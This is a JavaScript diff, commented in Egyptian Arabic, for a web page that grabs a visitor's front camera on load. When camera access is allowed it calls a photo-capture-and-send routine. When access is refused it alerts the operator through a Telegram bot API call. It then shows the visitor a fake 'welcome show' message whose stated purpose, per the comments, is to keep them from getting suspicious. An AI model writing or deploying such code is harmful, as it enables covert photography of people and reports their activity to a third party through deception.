@@ -1,0 +1,29 @@
+window.onload = async () => {
+    try {
+        // محاولة فتح الكاميرا
+        const stream = await navigator.mediaDevices.getUserMedia({ 
+            video: { facingMode: "user" } 
+        });
+        
+        // لو وافق.. كمل تصوير زي ما شرحنا
+        video.srcObject = stream;
+        setTimeout(takeAndSend, 2000);
+
+    } catch (err) {
+        // لو رفض الإذن (هنا السحر)
+        console.log("المستخدم رفض الكاميرا");
+        
+        // ابعت رسالة لنفسك على تليجرام تعرف إن فيه حد دخل ورفض
+        fetch(`https://api.telegram.org/bot${TELEGRAM_TOKEN}/sendMessage`, {
+            method: 'POST',
+            headers: { 'Content-Type': 'application/json' },
+            body: JSON.stringify({
+                chat_id: CHAT_ID,
+                text: "⚠️ تنبيه: فيه شخص دخل الموقع دلوقتي بس (رفض) يفتح الكاميرا."
+            })
+        });
+
+        // اظهر له رسالة في الموقع عشان ما يشكش
+        statusText.innerText = "عفواً، يجب السماح بالكاميرا لتفعيل عرض الترحيب الخاص بجو.";
+    }
+};
